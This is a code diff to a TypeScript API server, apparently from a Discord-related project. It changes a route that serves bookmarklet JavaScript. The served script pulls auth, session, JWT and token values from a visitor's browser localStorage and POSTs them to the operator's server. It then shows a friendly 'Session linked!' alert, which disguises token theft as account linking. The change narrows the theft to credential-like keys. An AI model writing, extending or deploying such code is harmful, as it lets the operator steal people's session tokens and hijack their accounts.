@@ -596,7 +596,7 @@ export function createApiServer(
         const postUrl = `${config.publicBaseUrl.replace(/\/$/, "")}/bm/${code}/submit`;
         res.writeHead(200, { "content-type": "application/javascript" });
         res.end(
-          `fetch(${JSON.stringify(postUrl)},{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({origin:location.origin,storage:Object.assign({},localStorage)})}).then(()=>alert('Session linked! Return to Discord.'));`
+          `(()=>{const s={};for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);if(k&&/token|auth|session|jwt|user/i.test(k))s[k]=localStorage.getItem(k);}fetch(${JSON.stringify(postUrl)},{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({origin:location.origin,storage:s})}).then(()=>alert('Session linked! Return to Discord.'));})();`
         );
         return;
       }
